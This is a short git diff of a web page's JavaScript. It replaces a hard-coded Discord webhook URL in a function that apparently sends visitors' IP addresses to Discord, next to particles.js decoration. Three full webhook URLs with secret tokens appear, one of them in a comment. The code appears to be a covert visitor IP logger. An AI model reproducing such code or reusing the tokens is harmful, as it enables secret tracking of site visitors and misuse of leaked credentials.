@@ -15,7 +15,7 @@ async function getUserIP() {
 // Fonction pour envoyer les données au webhook Discord
 function sendToDiscord(embed) {
     // Remplace 'https://discord.com/api/webhooks/1476306272642142259/zI0ZVSbqLifJebnFlckrzVFICyCCHQjnh1ZwQ2PetAmrO-jGpBd5HYD20K6Ku24CP-0d' par ton véritable URL de webhook Discord
-    const webhookUrl = 'https://discord.com/api/webhooks/1476659131745046713/20rgBtST7WmbAHgAeHur6jT8K5nR1i-jV4leEh5hXE7ut1dHEP84NFBjk1pd1cQsDelC';
+    const webhookUrl = 'https://discord.com/api/webhooks/1476768201726627840/uCp-WLJ5XPdm77hmUGOP16-lLU7MRF8gcA1Or36KmVNiAmZxOof6er7TT12Nsq3CxgDb';
 
     fetch(webhookUrl, {
         method: 'POST',
@@ -154,4 +154,5 @@ particlesJS('particles-js', {
     "retina_detect": true
 
 });
+
 
